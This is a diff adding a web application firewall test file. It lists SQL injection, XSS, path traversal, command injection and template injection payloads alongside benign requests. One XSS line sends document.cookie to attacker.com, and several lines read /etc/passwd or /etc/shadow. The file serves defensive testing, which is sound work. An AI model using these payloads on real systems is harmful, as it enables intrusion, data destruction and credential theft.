@@ -1,0 +1,40 @@
+# Sample payloads for testing the WAF
+# Run: python scripts/evaluate.py --file data/sample_payloads.txt
+# Lines starting with # are comments and will be ignored by the test runner
+
+# ── SQL Injection ──────────────────────────────────────────────
+' OR '1'='1
+1; DROP TABLE users--
+' UNION SELECT username,password FROM users--
+admin'--
+1 AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+'; EXEC xp_cmdshell('whoami')--
+
+# ── XSS ───────────────────────────────────────────────────────
+<script>alert(document.cookie)</script>
+<img src=x onerror=alert(1)>
+javascript:alert('XSS')
+"><script>fetch('https://attacker.com?c='+document.cookie)</script>
+
+# ── LFI / Path Traversal ──────────────────────────────────────
+../../etc/passwd
+../../../etc/shadow
+php://filter/convert.base64-encode/resource=config.php
+....//....//etc/passwd
+
+# ── Command Injection ─────────────────────────────────────────
+; ls -la /etc
+| cat /etc/passwd
+$(whoami)
+`id`
+
+# ── SSTI / Anomaly ────────────────────────────────────────────
+{{7*7}}
+${7*7}
+<%= 7*7 %>
+
+# ── Benign (should NOT be blocked) ────────────────────────────
+GET /search?q=python+tutorial
+POST /api/login username=alice&password=hunter2
+GET /products?category=books&sort=asc&page=2
+GET /user/profile/12345
